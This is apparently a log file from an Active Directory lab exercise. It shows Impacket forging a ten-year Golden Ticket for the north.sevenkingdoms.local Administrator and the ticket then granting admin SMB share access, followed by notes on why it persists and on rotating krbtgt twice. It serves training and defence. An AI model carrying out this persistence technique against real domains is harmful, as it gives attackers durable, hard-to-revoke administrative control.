@@ -1,0 +1,40 @@
+# 2026-06-28T03:23:16-10:00
+# phase: 4.5_domain-dominance
+# tag:   06_golden-ticket-persistence
+# command: bash /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_helpers/golden_persistence.sh
+---
+[*] Forge a Golden Ticket for the real Administrator (RID 500) — 10-year validity
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Creating basic skeleton ticket and PAC Infos
+[*] Customizing ticket for north.sevenkingdoms.local/Administrator
+[*] 	PAC_LOGON_INFO
+[*] 	PAC_CLIENT_INFO_TYPE
+[*] 	EncTicketPart
+[*] 	EncAsRepPart
+[*] Signing/Encrypting final ticket
+[*] 	PAC_SERVER_CHECKSUM
+[*] 	PAC_PRIVSVR_CHECKSUM
+[*] 	EncTicketPart
+[*] 	EncASRepPart
+[*] Saving ticket in Administrator.ccache
+
+[*] Ticket details:
+-rw-rw-r-- 1 kali kali 1378 Jun 28 03:23 /tmp/Administrator.ccache
+
+[*] Use the forged ticket — auth happens entirely offline from real credentials
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Windows 10 / Server 2019 Build 17763 x64 (name:WINTERFELL) (domain:north.sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [+] NORTH.SEVENKINGDOMS.LOCAL\Administrator from ccache (Pwn3d!)
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       [*] Enumerated shares
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       Share           Permissions     Remark
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       -----           -----------     ------
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       ADMIN$          READ,WRITE      Remote Admin
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       C$              READ,WRITE      Default share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       IPC$            READ            Remote IPC
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       NETLOGON        READ,WRITE      Logon server share
+SMB                      winterfell.north.sevenkingdoms.local 445    WINTERFELL       SYSVOL          READ,WRITE      Logon server share
+
+[*] PROOF: ticket is accepted because it's signed by krbtgt, no LDAP lookup of the user happens.
+[*] This is persistent: even if jon.snow is deleted, this ticket keeps working until krbtgt is reset *twice*.
+
+[*] Defensive note: rotating the krbtgt password twice (once is not enough — there's an N and N-1 key) invalidates ALL existing Golden Tickets.
